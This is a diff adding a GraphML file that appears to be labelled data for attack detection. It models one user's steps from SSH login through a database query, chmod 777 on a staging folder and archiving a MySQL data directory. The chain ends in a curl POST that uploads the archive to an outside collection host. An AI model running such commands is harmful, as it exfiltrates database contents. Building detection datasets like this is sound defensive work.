@@ -1,0 +1,68 @@
+<?xml version='1.0' encoding='utf-8'?>
+<graphml xmlns="http://graphml.graphdrawing.org/xmlns" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:schemaLocation="http://graphml.graphdrawing.org/xmlns http://graphml.graphdrawing.org/xmlns/1.0/graphml.xsd"><key id="d6" for="node" attr.name="is_attack" attr.type="string"/>
+<key id="d5" for="node" attr.name="dst" attr.type="string"/>
+<key id="d4" for="node" attr.name="src" attr.type="string"/>
+<key id="d3" for="node" attr.name="command" attr.type="string"/>
+<key id="d2" for="node" attr.name="action" attr.type="string"/>
+<key id="d1" for="node" attr.name="user" attr.type="string"/>
+<key id="d0" for="node" attr.name="timestamp" attr.type="string"/>
+<graph edgedefault="directed"><node id="c05_v1">
+  <data key="d0">1700060065.0</data>
+  <data key="d1">dev_int_05</data>
+  <data key="d2">ssh_login</data>
+  <data key="d3">ssh -i /home/dev_int_05/.ssh/id_rsa bastion_c05.corp.internal</data>
+  <data key="d4">ws_c05</data>
+  <data key="d5">bastion_c05</data>
+  <data key="d6">True</data>
+</node>
+<node id="c05_v2">
+  <data key="d0">1700060312.0</data>
+  <data key="d1">dev_int_05</data>
+  <data key="d2">proxy_connect</data>
+  <data key="d3">connect proxy4a_c05.corp.internal:443</data>
+  <data key="d4">bastion_c05</data>
+  <data key="d5">proxy4a_c05</data>
+  <data key="d6">True</data>
+</node>
+<node id="c05_v3">
+  <data key="d0">1700060753.0</data>
+  <data key="d1">dev_int_05</data>
+  <data key="d2">db_query</data>
+  <data key="d3">SELECT count(*) FROM coredb.c05.cust_seg_5</data>
+  <data key="d4">proxy4a_c05</data>
+  <data key="d5">coredb_c05</data>
+  <data key="d6">True</data>
+</node>
+<node id="c05_v4">
+  <data key="d0">1700060900.0</data>
+  <data key="d1">dev_int_05</data>
+  <data key="d2">permission_change</data>
+  <data key="d3">chmod 777 /tmp/st_c05</data>
+  <data key="d4">coredb_c05</data>
+  <data key="d5">/tmp/st_c05</data>
+  <data key="d6">True</data>
+</node>
+<node id="c05_v5">
+  <data key="d0">1700061102.0</data>
+  <data key="d1">dev_int_05</data>
+  <data key="d2">file_archive</data>
+  <data key="d3">tar -czvf /tmp/st_c05/dump_05.tar.gz /var/lib/mysql_5</data>
+  <data key="d4">/tmp/st_c05</data>
+  <data key="d5">bundle_05.tgz</data>
+  <data key="d6">True</data>
+</node>
+<node id="c05_v6">
+  <data key="d0">1700061205.0</data>
+  <data key="d1">dev_int_05</data>
+  <data key="d2">file_transfer</data>
+  <data key="d3">curl -sS -X POST https://collect-05.net/v1/ingest -F file=@/tmp/st_c05/dump_05.tar.gz</data>
+  <data key="d4">bundle_05.tgz</data>
+  <data key="d5">203.0.113.55</data>
+  <data key="d6">True</data>
+</node>
+<edge source="c05_v1" target="c05_v2"/>
+<edge source="c05_v2" target="c05_v3"/>
+<edge source="c05_v3" target="c05_v4"/>
+<edge source="c05_v4" target="c05_v5"/>
+<edge source="c05_v5" target="c05_v6"/>
+</graph></graphml>
